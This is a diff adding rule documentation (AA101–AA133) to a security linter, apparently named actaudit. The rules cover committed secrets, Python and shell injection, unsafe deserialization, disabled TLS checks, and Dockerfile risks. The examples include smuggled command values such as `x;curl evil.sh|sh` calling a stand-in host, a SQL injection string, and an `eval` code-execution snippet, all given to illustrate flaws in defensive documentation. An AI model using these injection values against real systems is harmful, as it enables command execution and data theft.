@@ -19,6 +19,19 @@
 | [AA013](#aa013-pin-comment-mismatch) | `pin-comment-mismatch` | medium | A `uses: owner/action@<sha> # vX.Y.Z` comment names a tag that doesn't point at that commit (needs `--verify-pins`). |
 | [AA014](#aa014-cache-poisoning) | `cache-poisoning` | medium | A job that publishes releases restores a GitHub Actions cache, which code running in other workflows on the default branch can overwrite; or `cache-mode: write` re-enables cache writes for events anyone can trigger. |
 | [AA015](#aa015-remote-script-execution) | `remote-script-execution` | low | A `run:` step pipes a downloaded script straight into a shell or interpreter (`curl ... | sh`), so whoever controls that URL runs code with the job's secrets. |
+| [AA101](#aa101-secret-in-code) | `secret-in-code` | high | A token, key, password or private key is written into a file in the repository. |
+| [AA110](#aa110-python-command-injection) | `python-command-injection` | critical | A shell runs a command string built from data (`os.system`, `subprocess` with `shell=True`, `sh -c`), so quotes, `;` or `$(...)` in that data run commands of their own. |
+| [AA111](#aa111-python-code-injection) | `python-code-injection` | critical | `eval`, `exec`, `compile` or a server-side template is given text built from data, so that data runs as code. |
+| [AA112](#aa112-python-sql-injection) | `python-sql-injection` | high | A SQL query is built by formatting values into its text instead of passing them as parameters. |
+| [AA113](#aa113-python-unsafe-deserialization) | `python-unsafe-deserialization` | high | Data is loaded with a format that can run code while loading (`pickle`, `marshal`, `dill`, `torch.load`, `yaml.load` without a safe loader). |
+| [AA114](#aa114-python-tls-verification-off) | `python-tls-verification-off` | medium | HTTPS requests are made without checking the server's certificate (`verify=False`, an unverified SSL context), so anyone on the network path can read and change them. |
+| [AA120](#aa120-shell-remote-script) | `shell-remote-script` | low | A script pipes a download straight into a shell or interpreter (`curl ... | sh`). |
+| [AA121](#aa121-shell-eval-injection) | `shell-eval-injection` | medium | `eval`, `sh -c` or `bash -c` runs text that includes variables, so shell syntax in their values runs as commands. |
+| [AA122](#aa122-shell-insecure-download) | `shell-insecure-download` | medium | A download or package install skips TLS certificate checks (`curl -k`, `wget --no-check-certificate`, `http.sslVerify=false`). |
+| [AA130](#aa130-dockerfile-runs-as-root) | `dockerfile-runs-as-root` | low | The image's final stage sets no `USER` (or sets root), so its process runs as root. |
+| [AA131](#aa131-dockerfile-remote-script) | `dockerfile-remote-script` | low | A `RUN` pipes a download into a shell (`curl ... | sh`), or `ADD` fetches a URL with no `--checksum`. |
+| [AA132](#aa132-dockerfile-unpinned-image) | `dockerfile-unpinned-image` | low | `FROM` uses an image with no tag or `:latest`, so every build may start from a different image. |
+| [AA133](#aa133-dockerfile-secret-in-build) | `dockerfile-secret-in-build` | high | A secret is written into an image layer: a literal in `ENV`/`ARG`, a secret build argument, or a credentials file copied in. |
 
 ## AA001 template-injection
 
@@ -327,3 +340,256 @@ Or use a maintained setup action pinned to a commit SHA.
 ### References
 
 - <https://docs.github.com/en/actions/reference/security/secure-use>
+
+## AA101 secret-in-code
+
+**Credential committed to the repository.** A token, key, password or private key is written into a file in the repository.
+
+Anything committed is readable by everyone who can read the repository, in every clone and fork, and stays in git history after the line is deleted. actaudit looks for well-known token formats (GitHub, AWS, Slack, Stripe, Google, GitLab, OpenAI, Anthropic, npm, PyPI and more), private keys, passwords in connection URLs, and literal values given to settings whose names say they are secret (`API_KEY = "..."`, `"password": "..."`, `TOKEN=...` in a committed `.env`). Placeholders, references (`${VAR}`, `os.environ[...]`) and template files (`.env.example`) are ignored, and files under tests, examples and docs are rated low.
+
+### How to fix
+
+1. Revoke or rotate the credential: deleting the line does not remove it from history.
+2. Read the new value at run time instead:
+
+```python
+api_key = os.environ["API_KEY"]
+```
+
+3. Keep local `.env` files out of git (`.gitignore`) and commit a `.env.example` with placeholders.
+4. If the history must be cleaned, use `git filter-repo`, then rotate anyway.
+
+### References
+
+- <https://docs.github.com/en/code-security/secret-scanning/about-secret-scanning>
+- <https://cwe.mitre.org/data/definitions/798.html>
+
+## AA110 python-command-injection
+
+**Shell command built from data (Python).** A shell runs a command string built from data (`os.system`, `subprocess` with `shell=True`, `sh -c`), so quotes, `;` or `$(...)` in that data run commands of their own.
+
+`os.system(f"convert {name} out.png")` hands the whole string to `/bin/sh`. If `name` is `x; curl evil.sh | sh`, the shell runs that too. actaudit follows values through assignments, string formatting and function calls, across the repository's modules, and rates the finding by where the data comes from: a web request (critical), the workflow's untrusted input such as a pull request title (critical), or command-line arguments, stdin and values it cannot trace (low; whoever runs a command-line tool can usually run commands already).
+
+### How to fix
+
+Run the program directly, with its arguments as a list; no shell parses them:
+
+```python
+subprocess.run(["convert", name, "out.png"], check=True)
+```
+
+If a shell is truly needed, quote every value with `shlex.quote()`. Validate values against an allow-list where you can, and put `--` before user-supplied arguments so they are not read as options.
+
+### References
+
+- <https://owasp.org/Top10/A03_2021-Injection/>
+- <https://cwe.mitre.org/data/definitions/78.html>
+- <https://docs.python.org/3/library/subprocess.html#security-considerations>
+
+## AA111 python-code-injection
+
+**Code or template evaluated from data (Python).** `eval`, `exec`, `compile` or a server-side template is given text built from data, so that data runs as code.
+
+`eval(expr)` runs any Python, including `__import__('os').system(...)`. Rendering a template whose source contains user text (`render_template_string(f"Hello {name}")`) lets `{{ ... }}` in that text run on the server. Ratings follow where the data comes from, as for AA110.
+
+### How to fix
+
+Use a parser for the data format instead of the interpreter:
+
+```python
+value = ast.literal_eval(text)   # literals only
+config = json.loads(text)
+```
+
+For templates, pass user values as variables: `render_template_string("Hello {{ name }}", name=name)`.
+
+### References
+
+- <https://owasp.org/Top10/A03_2021-Injection/>
+- <https://cwe.mitre.org/data/definitions/95.html>
+- <https://cwe.mitre.org/data/definitions/1336.html>
+
+## AA112 python-sql-injection
+
+**SQL query built from data (Python).** A SQL query is built by formatting values into its text instead of passing them as parameters.
+
+`cursor.execute(f"SELECT * FROM users WHERE name = '{name}'")` lets a name like `' OR 1=1 --` change the query: read other users' data, bypass logins, or modify and delete rows. actaudit reports queries built with f-strings, `%`, `+` or `.format()` from non-constant values and passed to `execute`, `executemany`, `raw`, `read_sql`, `sqlalchemy.text` and similar calls.
+
+### How to fix
+
+Let the driver insert values:
+
+```python
+cursor.execute("SELECT * FROM users WHERE name = %s", (name,))
+session.execute(text("SELECT * FROM users WHERE name = :name"), {"name": name})
+```
+
+Table and column names cannot be parameters: check them against a fixed list, or use `psycopg2.sql.Identifier`.
+
+### References
+
+- <https://owasp.org/Top10/A03_2021-Injection/>
+- <https://cwe.mitre.org/data/definitions/89.html>
+
+## AA113 python-unsafe-deserialization
+
+**Unsafe deserialization (Python).** Data is loaded with a format that can run code while loading (`pickle`, `marshal`, `dill`, `torch.load`, `yaml.load` without a safe loader).
+
+Unpickling runs code chosen by whoever wrote the data: a crafted pickle, PyTorch checkpoint, `joblib` file or `numpy` file with `allow_pickle=True` gives them code execution. `yaml.load` with the default or full loader can build arbitrary Python objects. Loading your own files is fine; loading files someone else can supply (uploads, downloads, caches, artifacts) is not.
+
+### How to fix
+
+```python
+data = json.loads(body)                       # instead of pickle.loads
+config = yaml.safe_load(stream)               # instead of yaml.load
+state = torch.load(path, weights_only=True)   # tensors only
+```
+
+If pickle is unavoidable, sign the data (`hmac`) and verify the signature before loading it.
+
+### References
+
+- <https://cwe.mitre.org/data/definitions/502.html>
+- <https://docs.python.org/3/library/pickle.html#restricting-globals>
+
+## AA114 python-tls-verification-off
+
+**TLS certificate checks turned off (Python).** HTTPS requests are made without checking the server's certificate (`verify=False`, an unverified SSL context), so anyone on the network path can read and change them.
+
+Without certificate checks, HTTPS only encrypts the connection to whoever answers: an attacker on the same Wi-Fi, a compromised router or a malicious proxy can impersonate the server, read credentials sent to it and change the responses (including downloaded code).
+
+### How to fix
+
+```python
+requests.get(url, verify="/etc/ssl/internal-ca.pem")   # trust a private CA
+ssl.create_default_context(cafile="internal-ca.pem")
+```
+
+### References
+
+- <https://cwe.mitre.org/data/definitions/295.html>
+
+## AA120 shell-remote-script
+
+**Downloaded script executed without verification (shell).** A script pipes a download straight into a shell or interpreter (`curl ... | sh`).
+
+`curl -sSL https://example.com/install.sh | bash` runs whatever the server returns at that moment. If the site, its CDN or the account behind it is compromised, every run executes the attacker's script. Over plain `http://`, anyone on the network path can swap it (rated high).
+
+### How to fix
+
+```bash
+curl -fsSLo install.sh https://example.com/install-1.4.2.sh
+echo "<sha256>  install.sh" | sha256sum --check
+bash install.sh
+```
+
+### References
+
+- <https://cwe.mitre.org/data/definitions/494.html>
+
+## AA121 shell-eval-injection
+
+**Variable text evaluated as a command (shell).** `eval`, `sh -c` or `bash -c` runs text that includes variables, so shell syntax in their values runs as commands.
+
+`eval "git checkout $BRANCH"` parses the value of `BRANCH` as shell code: a branch named `x;curl evil.sh|sh` runs that command. Rated critical when a workflow passes an outsider's input (a pull request title, a branch name) to the script, and low otherwise: a script's own arguments come from whoever runs it, and `$1` inside a shell function is that function's argument.
+
+### How to fix
+
+```bash
+git checkout -- "$BRANCH"          # instead of eval "git checkout $BRANCH"
+cmd=(docker run --rm "$image")
+"${cmd[@]}"                         # build commands as arrays
+```
+
+### References
+
+- <https://owasp.org/Top10/A03_2021-Injection/>
+- <https://cwe.mitre.org/data/definitions/78.html>
+
+## AA122 shell-insecure-download
+
+**TLS certificate checks turned off (shell).** A download or package install skips TLS certificate checks (`curl -k`, `wget --no-check-certificate`, `http.sslVerify=false`).
+
+With certificate checks off, anyone on the network path can impersonate the server and change what is downloaded or installed, which often means running their code.
+
+### How to fix
+
+```bash
+curl --cacert /etc/ssl/internal-ca.pem -fsSLO https://internal.example/tool.tgz
+```
+
+### References
+
+- <https://cwe.mitre.org/data/definitions/295.html>
+
+## AA130 dockerfile-runs-as-root
+
+**Container runs as root.** The image's final stage sets no `USER` (or sets root), so its process runs as root.
+
+A process running as root inside a container turns a bug in it into root in the container, and with a misconfigured runtime, mounted docker socket or kernel bug, on the host. Running as an ordinary user is a cheap layer of defence. Images based on distroless `nonroot` or Chainguard images are not reported.
+
+### How to fix
+
+```dockerfile
+RUN groupadd -r app && useradd -r -g app app
+USER app
+```
+
+### References
+
+- <https://docs.docker.com/build/building/best-practices/#user>
+- <https://cwe.mitre.org/data/definitions/250.html>
+
+## AA131 dockerfile-remote-script
+
+**Unverified download in an image build.** A `RUN` pipes a download into a shell (`curl ... | sh`), or `ADD` fetches a URL with no `--checksum`.
+
+Whatever the URL returns at build time ends up in the image. If the server or the account behind it is compromised, every image built afterwards carries the attacker's code. Over plain `http://`, anyone on the network path can swap it (rated high).
+
+### How to fix
+
+```dockerfile
+ADD --checksum=sha256:<sha256> https://example.com/tool-1.4.2.tgz /tmp/
+```
+
+### References
+
+- <https://docs.docker.com/reference/dockerfile/#add---checksum>
+- <https://cwe.mitre.org/data/definitions/494.html>
+
+## AA132 dockerfile-unpinned-image
+
+**Base image not pinned.** `FROM` uses an image with no tag or `:latest`, so every build may start from a different image.
+
+`latest` moves whenever the publisher pushes, so builds change silently, break on major upgrades, and pick up a compromised image the moment one is pushed. A version tag is better; a digest is immutable (tools like Renovate and Dependabot keep digests up to date).
+
+### How to fix
+
+```dockerfile
+FROM python:3.12-slim@sha256:<digest>
+```
+
+### References
+
+- <https://docs.docker.com/build/building/best-practices/#pin-base-image-versions>
+
+## AA133 dockerfile-secret-in-build
+
+**Secret baked into the image.** A secret is written into an image layer: a literal in `ENV`/`ARG`, a secret build argument, or a credentials file copied in.
+
+Everything in an image can be read by anyone who can pull it: `ENV` values, files copied in (even if a later layer deletes them) and, through `docker history`, build arguments used by `RUN`. Literal secrets are rated high, copied credential files medium, and secret-named build arguments low.
+
+### How to fix
+
+```dockerfile
+# syntax=docker/dockerfile:1
+RUN --mount=type=secret,id=npm_token \
+    NPM_TOKEN=$(cat /run/secrets/npm_token) npm ci
+```
+
+Build with `docker build --secret id=npm_token,env=NPM_TOKEN .`, and add `.env` and key files to `.dockerignore`.
+
+### References
+
+- <https://docs.docker.com/build/building/secrets/>
+- <https://cwe.mitre.org/data/definitions/538.html>
